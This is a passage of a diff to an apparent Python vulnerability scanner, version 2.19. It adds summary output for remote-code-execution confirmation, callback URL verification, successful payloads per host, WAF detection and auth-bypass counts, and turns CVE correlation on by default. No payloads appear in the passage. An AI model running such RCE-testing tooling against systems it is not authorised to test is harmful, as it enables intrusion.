+    print(f"[+] CVE correlation: {'enabled' if enable_cve_correlation else 'disabled'}")
+    if callback_url:
+        print(f"[+] Callback URL: {callback_url}")
+    else:
+        print(f"[*] No callback URL set (use --callback or CALLBACK_URL env var for RCE verification)")
 
     # Show CA cert status
     if args.ca_cert:
@@ -3351,8 +4090,10 @@ Examples:
     # Print summary
     vulnerable = [r for r in results if r.get('vulnerable')]
     high_confidence = [r for r in vulnerable if r.get('confidence') == 'high']
+    rce_confirmed = [r for r in results if r.get('rce_confirmed')]  # v2.19
+    critical_confidence = [r for r in vulnerable if r.get('confidence') == 'critical']  # v2.19
     waf_protected = [r for r in results if r.get('waf_protection', {}).get('protected')]
-    
+
     print("\n" + "=" * 60)
     print("SCAN SUMMARY")
     print("=" * 60)
@@ -3363,7 +4104,22 @@ Examples:
         print(f"Average: {duration/len(results):.2f}s per target")
     else:
         print("Average: N/A (no targets scanned)")
+
+    # v2.19 - RCE Confirmed section (most important)
+    if rce_confirmed:
+        print(f"\n[\033[91m!!! RCE CONFIRMED !!!\033[0m] {len(rce_confirmed)} target(s)")
+        for r in rce_confirmed:
+            rce_test = r.get('rce_test', {})
+            print(f"  • {r['url']}")
+            print(f"    Payload: {rce_test.get('payload_used', 'unknown')}")
+            print(f"    Endpoint: {rce_test.get('successful_endpoint', 'unknown')}")
+            print(f"    OS: {rce_test.get('os_detected', {}).get('os', 'unknown')}")
+            if rce_test.get('callback_url'):
+                print(f"    Callback: {rce_test.get('callback_url')} - CHECK FOR VERIFICATION!")
+
     print(f"\nPotentially Vulnerable: {len(vulnerable)}")
+    if critical_confidence:
+        print(f"  [\033[91m!!! RCE CONFIRMED !!!\033[0m] Critical (RCE): {len(critical_confidence)}")
     print(f"  [\033[91mCRITICAL\033[0m] High Confidence: {len(high_confidence)}")
     print(f"  [\033[93mWARNING\033[0m] Medium Confidence: {len([r for r in vulnerable if r.get('confidence') == 'medium'])}")
     print(f"  [\033[92mINFO\033[0m] Low Confidence: {len([r for r in vulnerable if r.get('confidence') == 'low'])}")
@@ -3415,12 +4171,28 @@ Examples:
         print(f"  - Targets with bypasses found: {len(auth_bypass_targets)}")
         print(f"  - Targets with RSC via bypass: {len(auth_bypass_with_rsc)}")
 
+    # v2.19 - Payload testing stats
+    if scanner.enable_payload_test and scanner.payload_tester:
+        pt_stats = scanner.payload_tester.get_stats()
+        print(f"\nRCE Payload Testing:")
+        print(f"  - RCE confirmed: {pt_stats['rce_confirmed_count']}")
+        print(f"  - OS fingerprints: {pt_stats['os_fingerprints']}")
+        if pt_stats['successful_payloads']:
+            print(f"  - Successful payloads:")
+            for host, info in pt_stats['successful_payloads'].items():
+                print(f"      • {host}: {info['payload']} @ {info['endpoint']}")
+
     print("=" * 60)
-    
+
     if vulnerable:
         print("\nVULNERABLE TARGETS:")
         for result in vulnerable:
-            confidence_label = {"high": "[\033[91mCRITICAL\033[0m]", "medium": "[\033[93mWARNING\033[0m]", "low": "[\033[92mINFO\033[0m]"}
+            confidence_label = {
+                "critical": "[\033[91m!!! RCE CONFIRMED !!!\033[0m]",
+                "high": "[\033[91mCRITICAL\033[0m]",
+                "medium": "[\033[93mWARNING\033[0m]",
+                "low": "[\033[92mINFO\033[0m]"
+            }
             label = confidence_label.get(result.get('confidence', 'low'), "[\033[90mUNKNOWN\033[0m]")
             waf = f" [WAF: {result['waf_protection']['waf_type']}]" if result.get('waf_protection', {}).get('protected') else ""
             score = result.get('confidence_score', 0)
@@ -3436,8 +4208,8 @@ Examples:
     # Save results
     save_results(results, args.format, args.output)
 
-    # CVE Correlation (if requested)
-    if args.correlate_cves and vulnerable:
+    # CVE Correlation (enabled by default in v2.19)
+    if enable_cve_correlation and vulnerable:
         print("\n" + "=" * 60)
         print("CVE CORRELATION")
         print("=" * 60)
